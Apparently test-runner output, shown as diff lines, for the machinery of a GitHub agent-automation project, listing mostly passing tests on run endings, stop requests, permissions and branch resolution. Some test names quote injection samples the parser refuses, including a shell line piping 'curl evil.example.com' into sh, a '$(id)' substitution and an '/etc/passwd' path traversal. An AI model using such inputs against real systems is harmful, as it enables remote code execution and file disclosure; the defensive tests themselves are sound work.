+(pass) read-secret-names.ts > declares nothing, loudly, when not told which config to trust [13.38ms]
+
+src/entrypoints/machinery/reconcile-github-session.test.ts:
+(pass) reconcile-github-session.ts > persists stable GitHub context before history and appends only new events [0.63ms]
+(pass) reconcile-github-session.ts > updates existing GitHub events in place without duplicating them [0.07ms]
+(pass) reconcile-github-session.ts > keeps a coherent timeline across repeated turns, edits, and deletions [0.21ms]
+(pass) reconcile-github-session.ts > preserves tool history and appends every comment observed before slash-command dispatch [0.15ms]
+(pass) reconcile-github-session.ts > an event that disappeared from a COMPLETE read is tombstoned, not dropped [0.06ms]
+(pass) reconcile-github-session.ts > an event missing from a read that did not complete is not tombstoned [0.10ms]
+(pass) reconcile-github-session.ts > stores the processed snapshot even when no result comment is posted [0.05ms]
+(pass) reconcile-github-session.ts > removing a GitHub event preserves assistant-tool adjacency [0.07ms]
+  Skipping current agent comment from shared context: id=101
+(pass) reconcile-github-session.ts > filters out only the current agent's own result comments [0.11ms]
+(pass) reconcile-github-session.ts > reuses the snapshot hash to skip unchanged context [0.12ms]
+(pass) reconcile-github-session.ts > a human comment containing an agent marker is not filtered [0.05ms]
+  Skipping operational notification from LLM context: id=302
+(pass) reconcile-github-session.ts > excludes marked operational notices but keeps human-action notifications [0.15ms]
+(pass) reconcile-github-session.ts > every event type reaches the agent, there being no policy that could drop one [0.14ms]
+(pass) the events file's completeness decides what the session records as deleted > a read that did not complete leaves the comment alone [29.09ms]
+(pass) the events file's completeness decides what the session records as deleted > a complete read that no longer holds the comment records the deletion [14.43ms]
+(pass) a rebuilt conversation is held to a budget > fits the budget, keeps the issue, the PR body and the newest comments, and marks the omission [1.04ms]
+(pass) a rebuilt conversation is held to a budget > takes at most 8 pictures across the conversation, newest first [0.86ms]
+(pass) a rebuilt conversation is held to a budget > a saved conversation is not cut, and what a rebuild left out is not appended later [2.37ms]
+
+src/entrypoints/machinery/reconcile-run-ending.test.ts:
+(pass) reconcile-run-ending.ts > a run that posted its ending leaves the thread alone [134.48ms]
+(pass) reconcile-run-ending.ts > a run that claimed and left no ending gets the notice — and the notice IS the ending [108.13ms]
+(pass) reconcile-run-ending.ts > the missing-ending notice names a parent that is parked on the node [154.38ms]
+(pass) reconcile-run-ending.ts > a parent that is not parked is not named — the notice keeps its silence [152.82ms]
+(pass) reconcile-run-ending.ts > a parent that closed is not named either [145.53ms]
+(pass) reconcile-run-ending.ts > a parent whose park was taken again is not named [151.15ms]
+(pass) reconcile-run-ending.ts > a run that claimed and ended green without its ending is settled from the thread [110.81ms]
+(pass) reconcile-run-ending.ts > a closed node gets no settlement, and its labels still come off [127.12ms]
+(pass) reconcile-run-ending.ts > the healed thread stays silent: a second watch for the same run posts nothing [132.80ms]
+(pass) reconcile-run-ending.ts > a newer run's claim stands the notice down [140.36ms]
+(pass) reconcile-run-ending.ts > a newer dispatch marker stands the notice down [150.55ms]
+(pass) reconcile-run-ending.ts > a newer run's takeover of the claimed ask stands the notice down [139.77ms]
+(pass) reconcile-run-ending.ts > no conflict posts the notice over a thread whose ask is on it [109.88ms]
+(pass) reconcile-run-ending.ts > the gates and the judgment are one reading, so no word can land between them [110.07ms]
+(pass) reconcile-run-ending.ts > the checks are never read on this path, so a conclusion on them stands nothing down [107.90ms]
+(pass) reconcile-run-ending.ts > a handover the failed run already settled is not settled again [133.18ms]
+(pass) reconcile-run-ending.ts > another run's record is not this run's settlement [109.04ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: no earlier ending (a new node's first run) [110.31ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: an earlier done [108.26ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: an earlier waiting [108.54ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: an earlier hand-off (the run was started by it) [109.56ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: an earlier stop [108.65ms]
+(pass) reconcile-run-ending.ts > a run that dies without its ending hands the labels to the person: an earlier limit [108.82ms]
+(pass) reconcile-run-ending.ts > a handover run that cancelled before it took the turn leaves no in-progress label [114.70ms]
+(pass) reconcile-run-ending.ts > a handover run that failure before it took the turn leaves no in-progress label [115.38ms]
+(pass) reconcile-run-ending.ts > a handover run that timed_out before it took the turn leaves no in-progress label [114.88ms]
+(pass) reconcile-run-ending.ts > a handover run that skipped before it took the turn leaves no in-progress label [113.43ms]
+(pass) reconcile-run-ending.ts > a node that carried no label still gets the waiting-for-person one [108.94ms]
+(pass) reconcile-run-ending.ts > a parent whose child is still working > the notice a dead run's watch posts does not hand the turn to a person [141.53ms]
+(pass) reconcile-run-ending.ts > a parent whose child is still working > a run that ended on its own is reconciled to the guard, not to waiting-for-person [204.66ms]
+(pass) reconcile-run-ending.ts > a node that closed takes both labels off and waits for nobody [126.45ms]
+(pass) reconcile-run-ending.ts > a removal is attempted only for a label the read says is on [103.06ms]
+(pass) reconcile-run-ending.ts > a thread past one page still names its ending [132.88ms]
+(pass) reconcile-run-ending.ts > a title that names no node does nothing at all, not even the read [73.88ms]
+(pass) reconcile-run-ending.ts > a run id that cannot be read stays silent — the comparison has nothing to compare [24.90ms]
+(pass) reconcile-run-ending.ts > an entry run that claimed nothing and did not die stays silent [243.80ms]
+(pass) reconcile-run-ending.ts > a run that died before it claimed settles the handover it never took [577.47ms]
+(pass) reconcile-run-ending.ts > a manual-comment run that claimed nothing owes no settlement, whatever became of it [472.94ms]
+(pass) reconcile-run-ending.ts > the settlement names the parent that is parked on the node [160.13ms]
+(pass) reconcile-run-ending.ts > the same run settled once: a thread carrying the record settles nothing more [134.95ms]
+(pass) reconcile-run-ending.ts > the machinery's own marker is a dispatched run's ask, not this entry run's [170.16ms]
+(pass) reconcile-run-ending.ts > a request placed after the run started is a later turn's, not this run's handover [158.15ms]
+(pass) reconcile-run-ending.ts > a handover another run claimed is that run's, and is not settled [139.57ms]
+(pass) reconcile-run-ending.ts > no start time to compare against settles nothing [157.46ms]
+(pass) reconcile-run-ending.ts > the command's own run — it claimed the command — gets the notice when it dies [116.11ms]
+(pass) reconcile-run-ending.ts > a run that claimed no ask stays silent — another run's claim is not its doing [137.30ms]
+(pass) reconcile-run-ending.ts > a backed-off run's green completion is silence [119.91ms]
+(pass) reconcile-run-ending.ts > a manual-comment run still carrying the workflow's old name stays silent [25.26ms]
+(pass) reconcile-run-ending.ts > a runner run that never claimed settles the marker its own dispatch created [217.54ms]
+(pass) reconcile-run-ending.ts > a settlement off a closed node is off even for a handover nobody took [119.95ms]
+(pass) reconcile-run-ending.ts > a handover a newer request took over is not settled from outside [170.19ms]
+(pass) reconcile-run-ending.ts > an entry run over an untouched thread stays silent [121.41ms]
+(pass) reconcile-run-ending.ts > a skipped run over a thread asking for nothing stays silent [120.88ms]
+(pass) reconcile-run-ending.ts > an ending whose only evidence is a quotation does not excuse the run [110.55ms]
+(pass) reconcile-run-ending.ts > a thread that cannot be read fails the watch instead of answering no [38.01ms]
+(pass) reconcile-run-ending.ts > a comment GitHub refuses fails the watch: the red run is the signal [161.77ms]
+(pass) reconcile-run-ending.ts: a claimed run that ended failure > the patrol will restart it: no notice, and the node ends waiting-for-retry only [281.34ms]
+(pass) reconcile-run-ending.ts: a claimed run that ended failure > a person spoke after the request: the notice is posted and the node ends waiting-for-person only [181.84ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > after 0 earlier restarts the patrol resumes it: no notice, no mention, waiting-for-retry [283.63ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > after 1 earlier restarts the patrol resumes it: no notice, no mention, waiting-for-retry [284.04ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > after 2 earlier restarts the patrol resumes it: no notice, no mention, waiting-for-retry [284.68ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > once the restarts reach the limit it goes to a person: the ending and the mention are written [183.08ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > a request that hung for the stall limit goes to a person even with no restart spent [181.91ms]
+(pass) reconcile-run-ending.ts: a run that failed on a temporary provider fault > a failure that is not temporary already carries its ending: the watch writes nothing and nothing resumes it [134.50ms]
+
+src/entrypoints/machinery/record-gh-calls.test.ts:
+(pass) record-gh-calls.ts > sums the job's file into gh-calls-<job>.json and logs the total [9.78ms]
+
+src/entrypoints/machinery/record-run-metadata.test.ts:
+(pass) record-run-metadata.ts > preserves the GitHub reconciliation version while updating run metadata [0.10ms]
+
+src/entrypoints/machinery/redact-stream.test.ts:
+(pass) redact-stream.ts > removes a credential from the kind of line the failure excerpt posts [11.91ms]
+(pass) redact-stream.ts > leaves ordinary log text alone [11.68ms]
+(pass) redact-stream.ts > passes empty input through [11.62ms]
+
+src/entrypoints/machinery/release-pr.test.ts:
+(pass) release-pr guard > an unset key is refused, naming the key [27.40ms]
+(pass) release-pr guard > an open marked release pull request refuses another [34.23ms]
+(pass) release-pr guard > an open pull request without the marker does not [33.88ms]
+(pass) release-pr bump > a change inside paths passes [30.53ms]
+(pass) release-pr bump > a change outside paths fails, naming the file [30.38ms]
+(pass) release-pr bump > no change fails [30.21ms]
+
+src/entrypoints/machinery/release-verify-entry.test.ts:
+(pass) the verification entry a release appoints > the release's own field is the answer [0.38ms]
+(pass) the verification entry a release appoints > a field the tree wrote into its own manifest does not name the program [0.13ms]
+(pass) the verification entry a release appoints > a release published before the field existed is a refusal, not an empty path [0.09ms]
+(pass) the verification entry a release appoints > a program outside the roots the first stage compares is refused [0.07ms]
+(pass) the verification entry a release appoints > a program the release does not ship is refused [0.07ms]
+(pass) the verification entry a release appoints > a release that cannot be read is refused with the reader's reason [0.08ms]
+(pass) the verification entry a release appoints > a tree that cannot say which release it is has no program to ask for [0.10ms]
+(pass) the verification entry a release appoints > the release downloaded is the one the tree names [0.09ms]
+(pass) the release extracted for the job that runs it > the runtime root and the manifest are written, and nothing else the release ships [0.37ms]
+(pass) the release extracted for the job that runs it > a listed path that climbs out of the directory is not written [0.07ms]
+
+src/entrypoints/machinery/reopen-if-branch-remains.test.ts:
+(pass) reopen-if-branch-remains.ts > a child merged into its parent's branch has no branch left, so nothing is reopened [15.93ms]
+(pass) reopen-if-branch-remains.ts > a parent closed before it reached main still has its branch: reopened, with the person mentioned and the way out [40.39ms]
+(pass) reopen-if-branch-remains.ts > a branch list that cannot be read reopens rather than letting the close stand [41.16ms]
+(pass) reopen-if-branch-remains.ts > a reopen GitHub refuses fails the job, so the jobs behind it do not run [21.83ms]
+
+src/entrypoints/machinery/report-cancelled-run.test.ts:
+(pass) report-cancelled-run.ts > posts a `stopped` ending answering the claim, tagged for a person, and publishes its id [51.63ms]
+(pass) report-cancelled-run.ts > turns red when the comment does not land — the log is the only record left [45.76ms]
+(pass) report-cancelled-run.ts > turns red when the ending does not read back as written [3574.84ms]
+(pass) report-cancelled-run.ts > a newer claim on the ask stands the closing down, and nothing posts [40.13ms]
+(pass) report-cancelled-run.ts > a newer dispatch on the thread stands the closing down [40.23ms]
+(pass) report-cancelled-run.ts > a node that closed stands the closing down [39.41ms]
+(pass) report-cancelled-run.ts > a thread nobody could read stands the closing down, and the step exits clean [37.55ms]
+(pass) report-cancelled-run.ts > a run that claimed no ask posts the record without reading the thread [39.00ms]
+(pass) report-cancelled-run.ts > a run that ended without cancelling and left no ending posts the missing-ending notice with its run URL [70.45ms]
+(pass) report-cancelled-run.ts > a run that already left its ending on the thread writes nothing [40.33ms]
+
+src/entrypoints/machinery/report-config-findings.test.ts:
+68 |         { match: ["workflow", "run"], stdout: "" },
+69 |       ]);
+70 |       expect(r.status, r.stderr).toBe(0);
+71 | 
+72 |       const dispatched = r.ghCalls.find((argv) => argv[0] === "workflow") ?? [];
+73 |       expect(dispatched.join(" "), "the run this issue needs is started by name, not by a comment").toContain("agent=engineer");
+                                                                                                         ^
+error: the run this issue needs is started by name, not by a comment
+
+Expected to contain: "agent=engineer"
+Received: ""
+
+      at <anonymous> (/home/runner/work/atomaton/atomaton/src/entrypoints/machinery/report-config-findings.test.ts:73:101)
+(fail) report-config-findings starting the agent > dispatches the agent the config named, on the issue it opened [71.64ms]
+(pass) report-config-findings starting the agent > a config naming no agent stops the run and names the key [21.86ms]
+(pass) report-config-findings starting the agent > a dispatch that does not go out warns, and the job still passes [38.91ms]
+(pass) report-config-findings starting the agent > an open issue already reporting this finding is left alone [26.75ms]
+
+src/entrypoints/machinery/report-pre-claim-failure.test.ts:
+(pass) report-pre-claim-failure.ts > settles the handover with a record of its own, naming the ask and the run [49.59ms]
+(pass) report-pre-claim-failure.ts > the patrol restarts the request > writes no record and no mention [45.05ms]
+(pass) report-pre-claim-failure.ts > the patrol restarts the request > a cancelled job keeps the record and the mention [57.74ms]
+(pass) report-pre-claim-failure.ts > names the parent that is parked on the node [68.41ms]
+(pass) report-pre-claim-failure.ts > a parent that is not parked is not named — the notice keeps its words [67.76ms]
+(pass) report-pre-claim-failure.ts > the thread is read before anything is posted [62.03ms]
+(pass) report-pre-claim-failure.ts > a run with no ask records that it had none [60.72ms]
+(pass) report-pre-claim-failure.ts > an ask another run already claimed is not settled [37.48ms]
+(pass) report-pre-claim-failure.ts > a successor request after the ask is a run still coming, so nothing is declared dead [37.59ms]
+(pass) report-pre-claim-failure.ts > a closed node is not told that a person's turn has come [36.54ms]
+(pass) report-pre-claim-failure.ts > a run that already settled its handover does not settle it again [37.29ms]
+(pass) report-pre-claim-failure.ts > a thread that cannot be read writes nothing, and says so in the log [36.81ms]
+(pass) report-pre-claim-failure.ts > resolves the person to mention when none was passed at all [62.83ms]
+(pass) report-pre-claim-failure.ts > turns red when the comment does not land — the log is the only record left [50.44ms]
+
+src/entrypoints/machinery/request-stop.test.ts:
+(pass) request-stop.ts > carries the tag the running job polls for [0.12ms]
+(pass) request-stop.ts > a receipt that quotes the removed comment is a quotation, and one that quotes nothing is not [0.16ms]
+(pass) request-stop.ts > is excluded from the agent's context [0.01ms]
+(pass) request-stop.ts > names whose comment it was, and notifies nobody [0.02ms]
+(pass) request-stop.ts > does not say the comment was removed before it has been [0.04ms]
+(pass) request-stop.ts > says the stop is not immediate, and that the run will report [0.02ms]
+(pass) request-stop.ts > names the work under this issue that the stop also reached [0.03ms]
+(pass) request-stop.ts > says nothing about other work when the stop reached none
+(pass) stopRequestedNotice on a comment that also carried commands > names what it carried, and says it did not run [0.05ms]
+(pass) stopRequestedNotice on a comment that also carried commands > is a stop the running job acts on [0.10ms]
+(pass) stopRequestedNotice on a comment that also carried commands > keeps the words, tagged as a quotation [0.05ms]
+(pass) stopRequestedNotice on a comment that also carried commands > quotes the comment the receipt is about to replace [0.02ms]
+(pass) stopRequestedNotice on a comment that also carried commands > says each one, for more than two commands [0.02ms]
+(pass) commandsAfterStop > is empty for a comment that only stops [0.06ms]
+(pass) commandsAfterStop > names the rest in the order they were written [0.03ms]
+(pass) commandsAfterStop > shows a malformed line as it was written [0.01ms]
+(pass) commandsAfterStop > does not count a command quoted inside prose [0.04ms]
+(pass) commandsAfterStop > does not name a command quoted inside a fence [0.02ms]
+(pass) parkExit > a park ends: the ending closes the claim the waiting ending held open [0.02ms]
+(pass) parkExit > a live run's claim is never ended by a stop receipt
+(pass) parkExit > a re-invoked parent working on the parked ask is not ended either
+(pass) parkExit > no claim, no exit
+(pass) parkEndedNotice > carries the ending that closes the parked claim [0.05ms]
+(pass) parkEndedNotice > names no command when the thread names no agent [0.02ms]
+(pass) parkEndedNotice > is not a quotation, so the readers see the ending [0.02ms]
+(pass) strandedAskExit > an ask nothing took is settled [0.05ms]
+(pass) strandedAskExit > a stop settles an ask inside the dispatch window, with a run listed, or with an unreadable listing [0.05ms]
+(pass) strandedAskExit > a claim on it is not a wait to end [0.01ms]
+(pass) strandedAskExit > an ending answering it is not a wait to end
+(pass) strandedAskExit > a settlement naming it is not a wait to end
+(pass) strandedAskExit > a node with no ask on it is nothing to settle
+(pass) strandedAskNotice > carries the record that says the handover never completed [0.07ms]
+(pass) strandedAskNotice > is not written in the turn's vocabulary [0.04ms]
+(pass) strandedAskNotice > is for the person, and nobody else's words [0.03ms]
+(pass) strandedAskNotice > leaves the thread a person's turn, as `wrapped-up` and not as a returned ending [0.08ms]
+(pass) strandedAskNotice > a person's comment after the record is kept, not removed by the guard's shaping [0.07ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > settles the wait as a handover that never completed, and gives the node back [199.47ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > the stop's own run is not the run that is coming [202.29ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a queued run does not hold the stop: the ask is settled and the run cancelled [204.57ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a run that took the ask is the one to wait for, so nothing is settled [148.88ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a run listing nobody could read still settles the ask, and cancels nothing [180.27ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > releases what the machinery was waiting on > a pending launch record is settled as stopped, and a receipt says so [148.85ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > releases what the machinery was waiting on > a launch record that already ended is left alone [134.84ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > releases what the machinery was waiting on > a queued validation run with no jobs does not keep the hold or the launch record [168.17ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > releases what the machinery was waiting on > a stale CI-wait hold marker is taken down [161.00ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > inside the dispatch window the stop settles the ask [201.67ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a park whose ending could not be posted keeps the node, and fails the step [85.81ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a parked node ends through the park's own exit, and only that [163.51ms]
+(pass) request-stop.ts on a request no run ever took up (#987) > a parked node whose thread names no agent gets the wording that names no command [162.04ms]
+(pass) request-stop.ts and a park a resumed run took back up (#1210) > the stop reaches the run that holds the node, and writes no ending of its own [147.96ms]
+(pass) request-stop.ts and a park a resumed run took back up (#1210) > a node held for its checks is still ended by the stop [164.26ms]
+(pass) request-stop.ts and the handover judgment (#998) > the stranded-ask handback posts and moves the labels when nothing newer took the turn [199.99ms]
+(pass) request-stop.ts and the handover judgment (#998) > a stop inside the dispatch window closes the marker and cancels the node's queued run [211.13ms]
+(pass) request-stop.ts and the handover judgment (#998) > a stand-down cancels nothing: the run that claimed the ask is the one that stops [166.32ms]
+(pass) request-stop.ts and the handover judgment (#998) > a run that claimed the ask in the window stands the stranded handback down [164.78ms]
+(pass) request-stop.ts and the handover judgment (#998) > a newer dispatch on the thread stands the stranded handback down [164.69ms]
+(pass) request-stop.ts and the handover judgment (#998) > an unreadable thread stands the stranded handback down [162.40ms]
+(pass) request-stop.ts and the handover judgment (#998) > the park ends even with a newer turn parked on the thread [163.51ms]
+(pass) request-stop.ts and the person who typed it > the person the run will report to is sent the stop request without the receipt [136.18ms]
+(pass) request-stop.ts and the person who typed it > anybody else still gets the receipt [133.63ms]
+(pass) request-stop.ts and the person who typed it > a stop that also carried commands still says what became of them [137.05ms]
+(pass) request-stop.ts, the receipt, and the delete > the receipt is posted, read back, and only then is the comment removed [135.26ms]
+(pass) request-stop.ts, the receipt, and the delete > a receipt that did not land leaves the comment where it is, and fails the step [111.90ms]
+(pass) request-stop.ts, the receipt, and the delete > a receipt that did not read back as written is not taken as landed [3647.99ms]
+(pass) request-stop.ts, the receipt, and the delete > a removal that failed is corrected on the thread [144.55ms]
+
+src/entrypoints/machinery/resolve-entry-agent.test.ts:
+(pass) resolve-entry-agent.ts > emits agent/number/type/notify when body starts with a slash command [27.29ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with write access starts the run, whatever the event says [26.91ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with admin access starts the run, whatever the event says [26.39ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with 'read' access starts nothing [26.88ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with 'none' access starts nothing [26.65ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with 'triage' access starts nothing [27.42ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with '' access starts nothing [26.94ms]
+(pass) resolve-entry-agent.ts > who may start a run > an author with 'surprise' access starts nothing [26.74ms]
+(pass) resolve-entry-agent.ts > who may start a run > a failed or unknown-user permission call starts nothing [54.43ms]
+(pass) resolve-entry-agent.ts > who may start a run > the author asked about is the one the thread holds, not the event's sender [26.49ms]
+(pass) resolve-entry-agent.ts > who may start a run > an issue that asks for no agent costs no permission call [14.85ms]
+(pass) resolve-entry-agent.ts > looks past an invisible tag above the command [26.34ms]
+(pass) resolve-entry-agent.ts > dispatches a bare command that closes the body [27.22ms]
+(pass) resolve-entry-agent.ts > dispatches the command below prose, past a path line that is not a command [26.62ms]
+(pass) resolve-entry-agent.ts > writes nothing when a sentence merely mentions an agent [14.70ms]
+(pass) resolve-entry-agent.ts > writes nothing when a later line only looks like a command [14.84ms]
+(pass) resolve-entry-agent.ts > a warned opening line does not veto a real command below it [26.45ms]
+(pass) resolve-entry-agent.ts > writes nothing when body has no slash command [14.85ms]
+(pass) resolve-entry-agent.ts > emits nothing when the only command is inside a fence [15.11ms]
+(pass) resolve-entry-agent.ts > reads the first command in prose, past a fenced sample [26.26ms]
+(pass) resolve-entry-agent.ts > dispatches what the thread holds now, not the payload's snapshot of it [26.32ms]
+(pass) resolve-entry-agent.ts > stops the step, writing nothing, when the issue cannot be read [14.66ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer"; curl evil.example.com | sh; #' (a quote escaping the shell string) [15.33ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer$(id)' (a command substitution) [14.55ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/engineer implement the thing' (instructions on the command line) [14.58ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/Engineer' (an uppercase name) [14.94ms]
+(pass) resolve-entry-agent.ts > emits nothing for '/../../etc/passwd' (a path traversal) [14.97ms]
+
+src/entrypoints/machinery/resolve-issue-branch.test.ts:
+(pass) resolve-issue-branch.ts > an unmerged branch is resumed [34.07ms]
+(pass) resolve-issue-branch.ts > a branch whose own tip a pull request landed is not resumed [42.42ms]
+(pass) resolve-issue-branch.ts > a branch that moved on after a pull request from it merged is resumed [34.63ms]
+(pass) resolve-issue-branch.ts > a branch whose tip is the merge commit a pull request from it created is not resumed [41.47ms]
+(pass) resolve-issue-branch.ts > an unreadable branch list starts on the base and says so [30.01ms]
+(pass) resolve-issue-branch.ts > an issue with no branch of its own starts on the base [35.77ms]
+(pass) resolve-issue-branch.ts > an update's follow-up issue > starts on the update branch the marker names, when origin has it [28.50ms]
+(pass) resolve-issue-branch.ts > an update's follow-up issue > starts on the base when origin has no such branch [41.77ms]
+(pass) resolve-issue-branch.ts > an update's follow-up issue > starts on the base without a marker, for a closed issue, and for a branch that is not an update's [109.11ms]
+To /tmp/atomaton-issue-branch-git-ZQEMxD/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-issue-branch-git-ZQEMxD/remote.git
+ * [new branch]      atomaton/issue-12 -> atomaton/issue-12
+Cloning into '/tmp/atomaton-issue-branch-git-ZQEMxD/work'...
+done.
+(pass) resolve-issue-branch.ts > a sub-issue with no branch of its own > starts detached on the parent's branch, resuming nothing [94.92ms]
+To /tmp/atomaton-issue-branch-git-JdDGKb/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-issue-branch-git-JdDGKb/remote.git
+ * [new branch]      atomaton/issue-13 -> atomaton/issue-13
+Cloning into '/tmp/atomaton-issue-branch-git-JdDGKb/work'...
+done.
+(pass) resolve-issue-branch.ts > a sub-issue with no branch of its own > with a parent that never committed, starts on the grandparent's branch and creates nothing [121.90ms]
+To /tmp/atomaton-issue-branch-git-Xbqt50/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-issue-branch-git-Xbqt50/work'...
+done.
+(pass) resolve-issue-branch.ts > a sub-issue with no branch of its own > a root issue starts on the base [64.23ms]
+To /tmp/atomaton-issue-branch-git-C8KDuI/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-issue-branch-git-C8KDuI/work'...
+done.
+(pass) resolve-issue-branch.ts > a sub-issue with no branch of its own > an unreadable parent starts on the base and says so [63.25ms]
+
+src/entrypoints/machinery/resolve-notify.test.ts:
+(pass) resolve-notify.ts > a human author is the answer [23.12ms]
+(pass) resolve-notify.ts > a notify tag beats the author [23.12ms]
+(pass) resolve-notify.ts > nothing to go on falls back to the repository owner [22.68ms]
+(pass) resolve-notify.ts > an unreadable issue falls back to the owner rather than to silence [22.88ms]
+
+src/entrypoints/machinery/resolve-orchestrator-parent.test.ts:
+(pass) resolve-orchestrator-parent.ts > resolves the parent via the GraphQL sub-issues API [22.88ms]
+(pass) resolve-orchestrator-parent.ts > prints nothing for an issue that has no parent [16.46ms]
+(pass) resolve-orchestrator-parent.ts > fails rather than printing an empty parent it could not read [16.54ms]
+
+src/entrypoints/machinery/resolve-pr-branch.test.ts:
+To /tmp/atomaton-pr-branch-bRD4nM/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-pr-branch-bRD4nM/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-pr-branch-bRD4nM/work'...
+done.
+(pass) resolve-pr-branch.ts > names the pull request's head branch when this repository has it [59.97ms]
+To /tmp/atomaton-pr-branch-N6nPRw/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-pr-branch-N6nPRw/work'...
+done.
+(pass) resolve-pr-branch.ts > a head branch of HEAD is refused rather than passed on [46.59ms]
+To /tmp/atomaton-pr-branch-oE0VIL/remote.git
+ * [new branch]      main -> main
+Cloning into '/tmp/atomaton-pr-branch-oE0VIL/work'...
+done.
+(pass) resolve-pr-branch.ts > a fork's head branch is refused, even when a branch of that name exists here [46.37ms]
+To /tmp/atomaton-pr-branch-gTm3hS/remote.git
+ * [new branch]      main -> main
+To /tmp/atomaton-pr-branch-gTm3hS/remote.git
+ * [new branch]      atomaton/issue-9 -> atomaton/issue-9
+Cloning into '/tmp/atomaton-pr-branch-gTm3hS/work'...
+done.
+(pass) resolve-pr-branch.ts > a head branch this repository does not have is refused [59.11ms]
+(pass) resolve-pr-branch.ts > an unreadable origin is not reported as a branch this repository lacks [27.76ms]
+(pass) resolve-pr-branch.ts > a failed read is no branch, not a failed run [21.64ms]
+(pass) resolve-pr-branch.ts > output that is not the JSON asked for is no branch either [21.19ms]
+(pass) resolve-pr-branch.ts > missing arguments resolve to no branch and still exit 0 [15.26ms]
+
+src/entrypoints/machinery/resolve-reranker.test.ts:
+(pass) the reranker cache key > folds the characters a cache key cannot hold [0.07ms]
+(pass) the reranker cache key > keys the default model under the prefix the cache restores [0.01ms]
+
+src/entrypoints/machinery/resolve-resume-agent.test.ts:
+(pass) resolve-resume-agent.ts > takes the agent from the most recent comment that names one [0.19ms]
+(pass) resolve-resume-agent.ts > skips comments that name no agent [0.50ms]
+(pass) resolve-resume-agent.ts > finds nothing on an issue no agent has run on [0.04ms]
+(pass) resolve-resume-agent.ts > falls back to the request when the run left no result comment [0.07ms]
+(pass) resolve-resume-agent.ts > the newest record wins, whichever kind it is [0.03ms]
+(pass) resolve-resume-agent.ts > a command from somebody who cannot write names nobody [0.03ms]
+(pass) resolve-resume-agent.ts > the notice quoting a removed comment does not name the next agent [0.05ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that could not be read is a warning, not a 'found no previous run' [24.00ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that was read and names an agent resumes it, and says nothing on the issue [23.86ms]
+(pass) resolve-resume-agent.ts under `!resume` > a thread that was read and names nobody reports it [30.41ms]
+
+src/entrypoints/machinery/restore-agent-session.test.ts:
+(pass) restore-agent-session.ts > uses context directories and allocates per-agent archive sequence numbers [0.16ms]
+(pass) restore-agent-session.ts > restores only the canonical context-scoped session [0.07ms]
+(pass) restore-agent-session.ts > keeps a store that could not be read apart from a store with no session in it [0.05ms]
+(pass) restore-agent-session.ts > a failed read stops the step and leaves the session it could not read alone [11.25ms]
+(pass) restore-agent-session.ts > a repository with no session branch yet starts fresh rather than failing [10.69ms]
+(pass) restore-agent-session.ts > a stored session is written out and read back [12.13ms]
+(pass) restore-agent-session.ts > recovery refuses to archive over a read it could not make [11.07ms]
+
+src/entrypoints/machinery/resume-subtree.test.ts:
+(pass) resume-subtree.ts > a node whose thread could not be read is warned about, not called unstopped [97.07ms]
+(pass) resume-subtree.ts > a node whose last run ended otherwise is not resumed, and nothing is warned about [99.24ms]
+
+src/entrypoints/machinery/resume-waiting-issue.test.ts:
+(pass) resume-waiting-issue.ts > completed: one resume comment on the waiting issue, and an agent is started [97.32ms]
+(pass) resume-waiting-issue.ts > a waiter already resumed for this issue is not resumed again [39.61ms]
+(pass) resume-waiting-issue.ts > not planned starts nothing [26.57ms]
+(pass) resume-waiting-issue.ts > no tag starts nothing [26.92ms]
+(pass) resume-waiting-issue.ts > a closed waiting issue starts nothing [34.16ms]
+
+src/entrypoints/machinery/run-environment-setup.test.ts:
+(pass) run-environment-setup.ts > runs configured setup commands in order [15.98ms]
+(pass) run-environment-setup.ts > aborts with the failing command's exit code [15.28ms]
+(pass) run-environment-setup.ts > no-ops quietly when no setup_commands are configured [14.33ms]
+(pass) run-environment-setup.ts > runs no extra when none is declared [15.02ms]
+(pass) run-environment-setup.ts > runs only the declared extra, after setup_commands [15.73ms]
+(pass) run-environment-setup.ts > fails loudly on an extra nobody declared [13.89ms]
+
+src/entrypoints/machinery/save-agent-session.test.ts:
+(pass) save-agent-session.ts > a save that did not land is written on the node's thread, and the step stays green [24.25ms]
